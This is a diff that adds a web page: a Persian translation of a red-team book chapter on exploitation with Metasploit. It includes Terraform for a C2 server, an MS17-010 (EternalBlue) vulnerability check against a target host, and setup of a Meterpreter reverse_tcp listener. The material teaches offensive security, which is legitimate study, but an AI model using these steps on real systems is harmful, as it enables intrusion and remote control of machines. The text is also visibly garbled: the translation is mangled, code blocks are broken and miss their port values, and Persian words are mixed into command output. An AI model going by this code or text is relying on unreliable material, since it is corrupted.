@@ -1,0 +1,572 @@
+<!DOCTYPE html>
+<html lang="fa" dir="rtl" data-theme="light">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>ترجمهٔ فصل ۰۸ · بهره‌برداری با Metasploit — مهندسی تیم سرخ</title>
+  <meta name="description" content="ترجمهٔ کامل فارسی فصل ۰۸ کتاب Red Team Engineering نوشتهٔ Casey Erdmann: بهره‌برداری با Metasploit (Exploitation with Metasploit).">
+  <meta name="author" content="gray-deer">
+  <meta name="theme-color" content="#9e2a22">
+  <meta property="og:title" content="ترجمهٔ فصل ۰۸ · بهره‌برداری با Metasploit — مهندسی تیم سرخ">
+  <meta property="og:description" content="ترجمهٔ کامل فارسی فصل ۰۸ کتاب Red Team Engineering نوشتهٔ Casey Erdmann: بهره‌برداری با Metasploit (Exploitation with Metasploit).">
+  <meta property="og:type" content="website">
+  <link rel="icon" href="../assets/img/favicon.svg" type="image/svg+xml">
+  <link rel="stylesheet" href="../assets/css/style.css">
+  <script>document.documentElement.classList.add("js");try{var t=localStorage.getItem("rte-theme");if(t==="dark"||t==="light")document.documentElement.dataset.theme=t;}catch(err){}</script>
+</head>
+<body class="page-translation">
+  <a class="skip-link" href="#main">پرش به محتوای اصلی</a>
+  <div class="paper-bg" aria-hidden="true"></div>
+  <div class="read-progress" aria-hidden="true"><i id="readBar"></i></div>
+
+  <header class="site-head" id="siteHead">
+    <div class="container head-inner">
+      <a class="brand" href="../index.html" aria-label="مهندسی تیم سرخ — خانهٔ کتاب">
+        <span class="brand-mark"><svg class="rte-mark" viewBox="0 0 32 32" fill="none" aria-hidden="true"><path d="M16 3.5 5.8 7.6v6.9c0 6 4.6 10.6 10.2 12.8 5.6-2.2 10.2-6.8 10.2-12.8V7.6z" stroke="currentColor" stroke-width="2" stroke-linejoin="round"/><path d="m12 11.5 4.5 4.5-4.5 4.5M17 20.5h3.5" stroke="currentColor" stroke-width="2.1" stroke-linecap="round" stroke-linejoin="round"/></svg></span>
+        <span class="brand-text">
+          <b>مهندسی تیم سرخ</b>
+          <small lang="en" dir="ltr">RED TEAM ENGINEERING · FA</small>
+        </span>
+      </a>
+      <nav class="site-nav" id="siteNav" aria-label="ناوبری اصلی"><a href="../index.html">خانهٔ کتاب</a><a href="../translation/index.html" class="active" aria-current="page">متن کتاب</a><a href="../index.html#roadmap">فصل‌ها</a><a href="../labs.html">آزمایشگاه‌ها</a><a href="../resources.html">منابع و واژه‌نامه</a></nav>
+      <div class="head-actions">
+        <a class="lib-link" href="../../../index.html" title="بازگشت به کتابخانهٔ gray-deer"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M5 12h14M13 6l6 6-6 6"/></svg><span>کتابخانه</span></a>
+        <button class="icon-btn" id="themeToggle" type="button" aria-label="تغییر تم روشن و تیره" title="تغییر تم">
+          <span class="ico-sun"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M2 12h2M20 12h2M5 5l1.5 1.5M17.5 17.5 19 19M19 5l-1.5 1.5M6.5 17.5 5 19"/></svg></span><span class="ico-moon"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M20 14.5A8.5 8.5 0 0 1 9.5 4 8.5 8.5 0 1 0 20 14.5Z"/></svg></span>
+        </button>
+        <button class="icon-btn nav-btn" id="navToggle" type="button" aria-label="باز و بسته کردن منو" aria-expanded="false" aria-controls="siteNav"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M4 7h16M4 12h16M4 17h16"/></svg></button>
+      </div>
+    </div>
+  </header>
+
+  <main id="main">
+
+    <div class="container chapter-layout">
+      <aside class="chapter-side translation-side"><details class="side-details" open><summary><span>فهرست ترجمهٔ کامل</span><span class="side-count">۱۵ واحد</span></summary><p class="side-label">شروع</p><nav class="side-nav"><a href="index.html"><span class="side-no">§</span><span>دربارهٔ ترجمه و فهرست</span></a></nav><p class="side-label">پیش‌درآمد · پیش‌درآمد</p><nav class="side-nav"><a href="front.html"><span class="side-no">§</span><span>پیش‌گفتار و مقدمه</span></a><a href="ch00.html"><span class="side-no">۰۰</span><span>ابزارهای حرفهٔ تهاجمی</span></a></nav><p class="side-label">بخش ۰۱ · توسعهٔ امنیت تهاجمی</p><nav class="side-nav"><a href="ch01.html"><span class="side-no">۰۱</span><span>بهره‌برداری از برنامه‌های وب</span></a><a href="ch02.html"><span class="side-no">۰۲</span><span>حملات احراز هویت</span></a><a href="ch03.html"><span class="side-no">۰۳</span><span>توسعه و توزیع بدافزار سفارشی</span></a></nav><p class="side-label">بخش ۰۲ · مهندسی امنیت تهاجمی</p><nav class="side-nav"><a href="ch04.html"><span class="side-no">۰۴</span><span>خودکارسازی استقرار زیرساخت امنیت تهاجمی</span></a><a href="ch05.html"><span class="side-no">۰۵</span><span>کاربست مبانی شبکه در پیاده‌سازی C2</span></a><a href="ch06.html"><span class="side-no">۰۶</span><span>تونل‌زنی معکوس VPN</span></a><a href="ch07.html"><span class="side-no">۰۷</span><span>مدیریت زیرساخت برای عملیات امنیت تهاجمی</span></a></nav><p class="side-label">بخش ۰۳ · امنیت تهاجمی در دنیای واقعی</p><nav class="side-nav"><a href="ch08.html" class="current" aria-current="page"><span class="side-no">۰۸</span><span>بهره‌برداری با Metasploit</span></a><a href="ch09.html"><span class="side-no">۰۹</span><span>استقرار جعبهٔ رهاسازی (Dropbox)</span></a><a href="ch10.html"><span class="side-no">۱۰</span><span>حملهٔ فیشینگ با تغییردهنده‌های C2</span></a><a href="ch11.html"><span class="side-no">۱۱</span><span>پیکربندی C2 چندکاربره</span></a></nav><p class="side-label">منابع · منابع و نمایه</p><nav class="side-nav"><a href="resources.html"><span class="side-no">م</span><span>منابع</span></a><a href="subject-index.html"><span class="side-no">ن</span><span>نمایهٔ موضوعی</span></a></nav><p class="side-label">مسیرهای دیگر</p><nav class="side-nav"><a href="../index.html"><span class="side-no">⌂</span><span>خانهٔ کتاب و نقشهٔ راه</span></a><a href="../labs.html"><span class="side-no">⚗</span><span>۸ آزمایشگاه تعاملی</span></a><a href="../resources.html"><span class="side-no">☰</span><span>منابع و واژه‌نامه</span></a></nav></details></aside>
+      <article class="chapter translation-page" data-chapter="ch08" data-chapter-title="بهره‌برداری با Metasploit">
+        <nav class="crumbs" aria-label="مسیر صفحه"><a href="../index.html">خانهٔ کتاب</a><span>/</span><a href="index.html">ترجمهٔ کامل</a><span>/</span><a href="index.html#part-3">بخش ۰۳ · امنیت تهاجمی در دنیای واقعی</a><span>/</span><span>فصل ۰۸</span></nav>
+
+        <header class="chapter-head">
+          <div class="chapter-kicker"><span class="pill pill-crimson">ترجمهٔ کامل · فصل ۰۸ از ۱۱</span><span class="pill">بخش ۳ · امنیت تهاجمی در دنیای واقعی</span></div>
+          <p class="chapter-en" lang="en" dir="ltr">Chapter 8 · Exploitation with Metasploit</p>
+          <h1>بهره‌برداری با Metasploit</h1>
+          <p class="chapter-tagline">آماده‌سازی سرور C2، اجرای Metasploit، گرفتن Callback، ماندگاری، غیرفعال‌کردن Windows Defender، Meterpreter و Mimikatz</p>
+          <div class="chapter-actions"><button type="button" class="btn btn-ink js-complete" data-complete="ch08"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="m5 12.5 4.5 4.5L19 7.5"/></svg> علامت‌گذاری به‌عنوان خوانده‌شده</button><span class="read-time"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3.5 2"/></svg> حدود ۳۴ دقیقه · ۵٬۷۶۸ کلمه</span></div>
+          <p class="translation-credit-line"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20v3H6.5A2.5 2.5 0 0 1 4 20.5Z"/></svg> ترجمهٔ فارسی با ذکر نام نویسنده · نویسندهٔ کتاب: <b lang="en" dir="ltr">Casey Erdmann</b> · <a href="index.html">دربارهٔ ترجمه</a></p>
+        </header>
+
+        
+    <section class="part-banner reveal" aria-label="آغاز بخش ۰۳ · امنیت تهاجمی در دنیای واقعی">
+      <div class="part-banner-no"><span>PART</span><b>۰۳</b></div>
+      <div class="part-banner-body">
+        <p class="part-banner-en" lang="en" dir="ltr">Part 3 · Offensive Security in the Real World</p>
+        <h2>بخش ۰۳ · امنیت تهاجمی در دنیای واقعی</h2>
+        <p class="part-banner-desc">سه سناریوی عملیاتی: بهره‌برداری و ماندگاری با Metasploit، استقرار جعبهٔ رهاسازی (Dropbox) با Empire، فیشینگ با Gophish و تغییردهنده‌های C2، و C2 چندنفره.</p>
+      </div>
+    </section>
+        
+        <details class="toc-box reveal translation-toc-box">
+          <summary><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20v3H6.5A2.5 2.5 0 0 1 4 20.5Z"/></svg> در این فصل می‌خوانید</summary>
+          <ol class="toc-box-list"><li><a href="#sec-1">تاکتیک ها، تکنیک ها و رویه ها</a></li><li><a href="#sec-2">سناریوهای عملی تیم قرمز</a></li><li><a href="#sec-3">دستیابی به دسترسی: پیکربندی یک سرور C2 با</a></li><li><a href="#sec-4">چرخش Metasploit در سرور C2</a></li><li><a href="#sec-5">راه اندازی پاسخ به تماس اکسپلویت</a></li><li><a href="#sec-6">بهره برداری از هدف</a></li><li><a href="#sec-7">حفظ دسترسی: ایجاد پایداری با Metasploit</a></li><li><a href="#sec-8">غیرفعال کردن Windows Defender</a></li><li><a href="#sec-9">تولید بار متری</a></li><li><a href="#sec-10">پیکربندی گزینه های ماندگاری</a></li><li><a href="#sec-11">با استفاده از Metasploit Cleanup Automation Resource</a></li><li><a href="#sec-12">اقدام بر اساس هدف: استخراج اعتبار با</a></li><li><a href="#sec-13">خلاصه</a></li></ol>
+        </details>
+        <div class="translation-body"><p>شما به بخش پایانی رسیدید. تبریک می گویم! چند فصل بعدی سناریوهای جالبی را ارائه می دهد تا نشان دهد که چگونه همه چیزهایی که تاکنون آموخته اید به عملیات تیم قرمز در دنیای واقعی ترجمه می شود. هنگامی که این سناریوهای دنیای واقعی را دنبال می کنید، یاد خواهید گرفت که چگونه دانش خود را از سیستم عامل ها و زیرساخت های امنیتی تهاجمی به روش های عملی تر به کار ببرید.</p>
+<p>سناریوی اول، در فصل 8، مبتنی بر بهره برداری کلاسیک با استفاده از چارچوب Metasploit است. این سناریو از دانش شما در مورد تنظیمات زیرساخت برای C2 و همچنین درک شما از شبکه ها برای دسترسی به یک هدف استخراج می شود. در سناریویی که در ادامه می آید (فصل 9)، زیرساخت VPN معکوسی را که ساخته اید در سناریویی اعمال می کنید که در آن از فریمورک C2 Empire در کنار فریم ورک Impacket برای دسترسی داخلی استفاده می کنید. در سناریوی نهایی (فصل 10)، دانش توسعه نرم افزار خود را با مهارت های خود در فیشینگ به منظور دستیابی به سازش از راه دور از طریق یک کیت ابزار سفارشی C2 به کار خواهید برد. پس از همه اینها، فصل 11 سایر چارچوب های C2 را پوشش می دهد که از تنظیمات چند کاربره مفید در عملیات تیم قرمز بزرگتر پشتیبانی می کند.</p>
+<h2 id="sec-1">تاکتیک ها، تکنیک ها و رویه ها</h2>
+<p>در ادامه، تمرکز ما در درجه اول بر روی تکنیک‌های بخش TTP خواهد بود، اما درک اینکه چگونه هر قطعه در جریان کار تیم قرمز قرار می‌گیرد مفید است، بنابراین من آنها را به طور خلاصه در اینجا تعریف کرده‌ام:</p>
+<p>تاکتیک‌ها: ایده‌ها، استراتژی‌ها یا مفاهیم خاصی که برای رسیدن به یک هدف استفاده می‌شوند. به عنوان مثال می توان به یک حرکت خاص در یک بازی شطرنج یا یک بازی استراتژیک در یک ورزش تیمی اشاره کرد.</p>
+<ul><li><span class="li-text">تکنیک‌ها «روش‌هایی که از طریق آنها می‌توان به یک تاکتیک دست یافت،</span></li></ul>
+<p>مانند مخفی کردن یک فایل اجرایی در یک دایرکتوری خاص، یا استفاده از redirectorها برای کمک به مبهم کردن ارتباطات C2.</p>
+<ul><li><span class="li-text">رویه ها «مراحل و فرآیندهایی که توسط آن تاکتیک ها و</span></li></ul>
+<p>تکنیک ها اجرا می شوند. مثال‌ها ممکن است گردش کاری باشد که برای انجام یک عملیات استفاده می‌کنید (تیم قرمز یا غیره)، یا ترتیب عملیاتی که برای ایستادن زیرساخت‌ها به عنوان مهندس پلتفرم دنبال می‌کنید.</p>
+<ul><li><span class="li-text">TTPها تجارت مفیدی در تیم قرمز هستند زیرا ارائه می دهند</span></li></ul>
+<p>مراحل قابل اندازه گیری؛ شما می توانید پیشرفت خود را در ارزیابی تیم قرمز با نظارت بر TTP هایی که از آنها استفاده می کنید، ردیابی کنید. TTPها به یک تیم قرمز اجازه می دهند تا شبیه سازی تهدید را انجام دهند، فرآیند تقلید از یک تهدید دنیای واقعی با تلاش برای فکر و عمل مانند یک عامل تهدید شناخته شده. برخلاف یک آزمایش کننده نفوذ، که معمولاً در تلاش برای شناسایی آسیب پذیری های فنی است، یک عضو تیم قرمز مانند یک مجرم واقعی هدف گرا است. برای مثال، اگر مجرمی به سازمانی حمله کند، به دلیل خاصی و با هدفی خاص این کار را انجام می دهد، حتی اگر این هدف صرفاً ایجاد هرج و مرج گسترده باشد.</p>
+<p>وقتی یک سازمان برای ارزیابی تیم قرمز به اندازه کافی بالغ است، به این معنی است که سازمان تهدیدات جنایی در دنیای واقعی را شناسایی کرده است که ممکن است آن را هدف قرار دهد. بر اساس این تهدیدات و اهداف مرتبط، یک تیم قرمز می‌تواند یک مدل تهدید ایجاد کند و آن را در یک طرح گام به گام سازماندهی کند که دقیقاً تهدید واقعی را تقلید کند. خواه هدف شامل عملیات "خراش و گرفتن" برای به خطر انداختن سیستم ها و سرقت داده ها از یک دفتر باشد یا یک عملیات مخفیانه تر که اعتبار یک کاربر خاص را هدف قرار می دهد، T'T'P ها ابزاری برای اندازه گیری موفقیت تعامل فراهم می کنند.</p>
+<p>به طور کلی، تیم های قرمز باید به TTP های خود پایبند باشند، اما با برخی احتیاط ها. اگر قوانین درگیری شما به شما اجازه می دهد که خلاق باشید تا از شناسایی فرار نکنید، باید از این فرصت ها استفاده کنید. شما همیشه باید هر کاری که لازم است (در حد منطق) انجام دهید</p>
+<p>رسیدن به هدف با این حال، پایبندی به TTP ها به مشتری شما کمک می کند تا قابلیت های دفاعی خود را در برابر انواع خاصی از دشمنان اندازه گیری کند.</p>
+<h2 id="sec-2">سناریوهای عملی تیم قرمز</h2>
+<p>در فصل‌های بعدی، سه سناریو عملی را بررسی خواهید کرد که نحوه ایجاد زیرساخت برای عملیات تیم قرمز شبیه‌سازی شده را نشان می‌دهد:</p>
+<p>سناریو 1: بهره برداری کلاسیک</p>
+<ul><li><span class="li-text">شما با یک سناریوی اساسی که شامل یک بهره برداری کلاسیک است شروع می کنید</span></li></ul>
+<p>رویداد شما یک سرور ساده C2 ​​را با استفاده از Metasploit برای گرفتن پوسته از یک هدف با یک آسیب پذیری شناخته شده برپا خواهید کرد. وقتی این سیستم هدف از طریق اینترنت به سرور C2 شما متصل می‌شود، دیدگاه‌ها را از نقش مهندسی به نقش تیم قرمز تغییر می‌دهید تا ببینید چگونه تلاش‌های شما برای راه‌اندازی زیرساخت فنی اکنون از عملیات تیم قرمز شما پشتیبانی می‌کند.</p>
+<p>سناریو 2: معکوس تونل VPN</p>
+<ul><li><span class="li-text">در این سناریو، مفهوم تونل زنی معکوس VPN را دوباره مرور خواهید کرد</span></li></ul>
+<p>از فصل 6، استقرار یک dropbox برای بهره برداری از یک سیستم. شما از یک سرور C2 که PowerShell Empire را اجرا می‌کند، برای مدیریت بارهای ایمپلنت و تماس‌های برگشتی از سیستم در معرض خطر استفاده خواهید کرد.</p>
+<p>سناریو 3: فیشینگ</p>
+<ul><li><span class="li-text">در این سناریوی مهندسی اجتماعی، همه چیز را ارتقا خواهید داد،</span></li></ul>
+<p>استفاده از Gophish برای راه اندازی یک کمپین فیشینگ که یک ایمپلنت سفارشی C2 را به هدف شما تحویل می دهد. این ایمپلنت به یک Redirector C2 - که شما آن را با چارچوب بدون سرور از طریق توابع AWS Lambda پیکربندی می‌کنید - که اتصالات را به سرور C2 سفارشی شما ارسال می‌کند، تماس می‌گیرد.</p>
+<ul><li><span class="li-text">این سناریوها با فصل پایانی دنبال می شوند که به معرفی آن می پردازد</span></li></ul>
+<p>مفهوم کارکردن چند کاربر با هم با استفاده از سرورهای مشترک C2. این رویکرد "چند نفره" مزایای بسیاری دارد و منحصر به فرد است</p>
+<p>عملیات امنیتی تهاجمی - بیشتر شبیه راه‌اندازی سرور بازی ویدیویی است تا اجرای زیرساخت‌های سنتی شرکتی.</p>
+<p>این سناریوها منعکس کننده موقعیت هایی هستند که احتمالاً در تعاملات امنیتی تهاجمی در دنیای واقعی با آنها مواجه خواهید شد، و به همین ترتیب، ساختار آنها به گونه ای است که برنامه ریزی و اجرای عملیات واقعی تیم قرمز را منعکس می کند.</p>
+<p>در این سناریوی اول، شما به عنوان بخشی از ارزیابی تیم قرمز عمل می کنید که سیستم آسیب پذیر به MS17-010 (EternalBlue) را شناسایی می کند، یک نقص امنیتی گسترده در پروتکل SMB مایکروسافت که امکان اجرای کد از راه دور را در سیستم های ویندوزی فراهم می کند. این سناریو نوعی رویداد را به تصویر می‌کشد که احتمالاً در حرفه امنیتی تهاجمی خود با آن مواجه خواهید شد و تجربه عملی راه‌اندازی و استفاده از یک سرور خارجی واقعی C2 را به شما می‌دهد. شما روش معمول تیم قرمز را پس از مرحله شناسایی دنبال خواهید کرد: دستیابی به دسترسی، حفظ دسترسی، و سپس اقدام بر روی هدف، که در این مورد، برداشت رمز عبور متن واضح است.</p>
+<p>در این سناریو و موارد بعدی، شما به عنوان مهندس عمل می کنید. در این مورد، شما با یک اپراتور جفت می شوید که به ساختمان سازمان مشتری نفوذ کرده و لپ تاپ خود را به شبکه محلی متصل کرده است. هنگامی که آنها جایگاهی را در سیستم شناسایی کردند، با شما برای ایجاد دسترسی از راه دور از طریق یک سرور C2 خارجی همکاری خواهند کرد. داشتن دسترسی خارجی به این معنی است که اگر گرفتار شوند و مجبور به فرار سریع شوند، می توانند بدون از دست دادن پیشرفت این کار را انجام دهند زیرا سیستم های در معرض خطر به جای لپ تاپ شخصی آنها به زیرساخت C2 شما متصل می شوند. شما همچنین به صورت دستی برخی از فعالیت‌های پس از بهره‌برداری را انجام خواهید داد، اگرچه در یک تعامل در دنیای واقعی</p>
+<p>می‌خواهید تا حد امکان اینها را اسکریپت کنید تا دسترسی را حفظ کنید، مخصوصاً با یک سوء استفاده ناپایدار مانند MS17-010.</p>
+<p>برای دنبال کردن این مثال، توصیه می‌کنم از ماشین مجازی Metasploit-able 3 از Rapid7 (https://github.com/rapid 7/metasploitable3) استفاده کنید، که در میان سایر نقص‌های امنیتی در برابر MS17-010 آسیب‌پذیر است. در عوض، می توانید به صورت دستی یک بار Meterpreter ایجاد کنید و آن را روی هر یک از VM های Vagrant ارائه شده اجرا کنید تا یک اتصال پوسته موفق به سرور C2 که ایجاد می کنید شبیه سازی کنید.</p>
+<h2 id="sec-3">دستیابی به دسترسی: پیکربندی یک سرور C2 با</h2>
+<p>Terraform</p>
+<p>سرور C2 خود را با استفاده از دایرکتوری base-c2 در https://github.com/3ndG4me/Offensive-Security-Engineering. پیکربندی می‌کنید. «کد Terraform ارائه‌شده یک سرور C2 را با پورت‌هایی پیکربندی‌شده برای گرفتن پوسته‌ها ایجاد می‌کند و بر اساس مخزن کالی لینوکس Offensive Security ساخته می‌شود، که با بسیاری از ابزارهای مورد نیاز شما از پیش پیکربندی شده است. کد Terraform همچنین به طور خودکار ابزارهای اضافی مورد نیاز برای سناریوهای بعدی را نصب می کند، بنابراین فرآیند راه اندازی در مقایسه با سایر اسکریپت ها کمی طولانی تر خواهد بود. اکثر این کدها را قبلا دیده اید:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">hcl</span></div><pre><code class="language-hcl">resource "aws_security_group" "c2_group" {
+
+  description = "Allow ports for C2 listeners and SSH access"
+
+  # Open common web ports for C2.
+  ingress {
+  cidr_blocks = ["0.0.0.0/0"]
+}
+
+ingress {</code></pre></div>
+<p>from_port = 443</p>
+<p>443 to_port = پروتکل = "tcp</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">hcl</span></div><pre><code class="language-hcl">  cidr_blocks = ["0.0.0.0/0"]
+}
+
+# Some more 1337 ports for C2 for fun.
+ingress {
+  cidr_blocks = ["0.0.0.0/0"]
+}
+
+ingress {
+  }
+
+# Armitage Teamserver port for multiplayer; might want to restrict by IP.
+  ingress {
+  cidr_blocks = ["0.0.0.0/0"]
+}
+
+# C2 to ports that are over 9000; also for fun.
+ingress {
+  cidr_blocks = ["0.0.0.0/0"]
+}
+
+# Wide range of arbitrary ports including some nonstandard web ports for C2.
+ingress {
+  cidr_blocks = ["0.0.0.0/0"]
+}
+
+# SSH for remote access; might want to lock down your IP prior to
+# rolling out.
+ingress {
+  cidr_blocks = [var.access_addr]
+}
+
+egress {
+    cidr_blocks = ["0.0.0.0/0"]
+  }
+}
+
+resource "aws_instance" "primary_c2" {
+provisioner "file" {
+
+  destination = "/tmp/c2_setup.sh"
+  connection {</code></pre></div>
+<p>نوع 110 = "ssh" 111 کاربر = "kali"</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">      112 private_key = file("~/.ssh/primary-c2-key.pem")
+
+}
+}
+
+provisioner "remote-exec" {
+  inline = ["chmod +x /tmp/c2_setup.sh &amp;&amp; sudo /tmp/c2_setup.sh"]
+  connection {</code></pre></div>
+<p>120 نوع = "ssh" 121 کاربر = "kali"</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">          122 private_key = file("~/.ssh/primary-c2-key.pem")
+
+    }
+  }
+
+  tags = {
+    Name = "Primary C2"
+  }
+}
+
+output "IP" {
+  value = aws_instance.primary_c2.public_ip
+}</code></pre></div>
+<p>تفاوت اصلی با آنچه قبلا دیده اید این است که شما در حال باز کردن تعداد کمی پورت دیگر مانند 80 و 443 برای فعالیت های C2 هستید. در پایان فهرست، عبارت provisioner یک اقدام remote-exec را تنظیم می کند که هر کدی را که می خواهید پس از چرخش سرور اجرا می کند. اگر می خواهید راه اندازی پروژه نمک را از فصل 7 به طور خودکار انجام دهید، این نقطه شروع خوبی است. در این مورد، remote-exec اسکریپت c2_setup.sh را از دایرکتوری base-c2 اجرا می کند.</p>
+<p>برای اجرای این کد، terraform application را اجرا کنید. وقتی کامل شد، باید یک آدرس IP برای دسترسی به سرور ببینید، همانطور که در اینجا نشان داده شده است:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">Apply complete! Resources: 2 added, 0 changed, 0 destroyed.
+
+Outputs:
+IP = 3.21.114.20</code></pre></div>
+<p>با میزبانی سرور C2 خود و در حال اجرا، شما آماده هستید تا Metasploit را به عنوان سرور C2 خود بچرخانید. Metasploit یک ابزار فوق العاده برای تهاجمی است</p>
+<p>عملیات امنیتی و همراه با لینوکس کالی است. با این حال، بسیار رایج است، بنابراین در اکثر سناریوهای دنیای واقعی به راحتی قابل شناسایی است، مگر اینکه بارهای شما به اندازه کافی مبهم باشند. برای این سناریو، ما فرض می‌کنیم که هدف شما هم فاقد EDR پیشرفته و هم مدیریت پچ مناسب است.</p>
+<h2 id="sec-4">چرخش Metasploit در سرور C2</h2>
+<p>قبل از شروع Metasploit، باید اطمینان حاصل کنید که نمونه C2 شما حتی در صورت از دست دادن دسترسی SSH باقی می ماند. ساده ترین راه استفاده از tmux است، ابزاری که به همراه اسکریپت های ارائه شده از قبل نصب شده است و جلسات ترمینال شما را حتی در صورت قطع ارتباط فعال نگه می دارد. از طریق SSH به سرور C2 خود متصل شوید و یک جلسه tmux جدید به صورت زیر ایجاد کنید:</p>
+<ul><li><span class="li-text">حالا اگر اتصال SSH شما قطع شود، پوسته یا C2 خود را از دست نخواهید داد</span></li></ul>
+<p>فرآیند بعد، Metasploit را شروع کنید:</p>
+<p>ec2-user@kali:~$ sudo msfconsole</p>
+<ul><li><span class="li-text">شکل 8-1 خروجی را نشان می دهد که باید ببینید.</span></li></ul>
+<figure class="md-figure"><img src="../assets/img/figures/rte-356_1.png" alt="شکل کتاب" loading="lazy" decoding="async"><figcaption>شکل کتاب</figcaption></figure>
+<figure class="md-figure"><img src="../assets/img/figures/rte-357_1.png" alt="شکل کتاب" loading="lazy" decoding="async"><figcaption>شکل کتاب</figcaption></figure>
+<p>ماژول برای دریافت و مدیریت اتصالات C2. با این حال، در این مرحله، شما نوع بار مورد نیاز خود را نمی دانید. یک راه حل این است که از شنونده عمومی/تمام payload استفاده کنید، اما بسته به پوسته ای که گرفتار می شود، می تواند نتایج متفاوتی داشته باشد. خوشبختانه، اپراتور در محل شما برخی از داده های شناسایی در مورد سیستم هدف را به شما داده است:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">msf6 exploit(windows/smb/ms17_010_eternalblue) &gt;
+[*] 192.168.2.104:445 - Using auxiliary/scanner/smb/smb_ms17_010 as check
+
+[+] 192.168.2.104:445 - Host is likely VULNERABLE to MS17-010! - Windows 7
+Professional
+7601 Service Pack 1 x64 (64-bit)
+[*] 192.168.2.104:445 - Scanned 1 of 1 hosts (100% complete)
+[+] 192.168.2.104:445 - The target is vulnerable.</code></pre></div>
+<p>به نظر می رسد هدف یک سیستم ویندوز 7 x64 بیتی است، بنابراین شما به اپراتور خود خواهید گفت که از محموله معکوس TCP x64-bit Meterpreter استفاده کند.</p>
+<h2 id="sec-5">راه اندازی پاسخ به تماس اکسپلویت</h2>
+<p>شنونده خود را برای این بار پیکربندی کنید و آن را به صورت زیر شروع کنید:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">[*] Starting persistent handler(s)...
+msf6 &gt;
+msf6 exploit(multi/handler) &gt;
+PAYLOAD =&gt; windows/x64/meterpreter/reverse_tcp
+msf6 exploit(multi/handler) &gt;
+
+Module options (exploit/multi/handler):</code></pre></div>
+<p>نام تنظیم فعلی توضیحات مورد نیاز</p>
+<p>فرآیند EXITFUNC بله تکنیک خروج (پذیرفته شده: '', seh, thread,</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">process, none)
+
+specified)</code></pre></div>
+<p>LPORT 4444 بله پورت Listen</p>
+<p>هدف بهره برداری: شناسه نام</p>
+<ul><li><span class="li-text">هدف عام</span></li></ul>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">msf6 exploit(multi/handler) &gt;
+LHOST =&gt; 172.31.19.92
+Msf6 exploit(multi/handler) &gt;
+[*] exec: ifconfig
+
+eth0: flags=4163&lt;UP,BROADCAST,RUNNING,MULTICAST&gt; mtu 9001</code></pre></div>
+<p>inet 172.31.19.92 netmask 255.255.240.0 پخش 172.31.31.255 inet6 fe80::4bd:c7ff:fe60:f878 prefixlen 64 scopeid 0x20&lt;Link&gt; ether 06:bd:c7:60:f0:78 tx. 78085 بایت 109490673 (104.4 MiB) خطاهای RX @ کاهش یافته 0 اضافه کردن</p>
+<p>inet 127.0.0.1 netmask 255.0.0.0 inet6::1 prefixlen 128 scopeid 0x10&lt;host&gt; loop txqueuelen 1000 (Local Loopback) بسته‌های RX 4 بایت 156 (156.0 B) خطاهای RX بسته‌بندی شده بیش از 0 @ ns 156 (156.0 B) خطاهای TX @ کاهش یافته © overruns © حامل 0 برخورد 0</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">msf6 exploit(multi/handler) &gt;
+LPORT =&gt; 80
+msf6 exploit(multi/handler) &gt;
+ExitOnSession =&gt; false</code></pre></div>
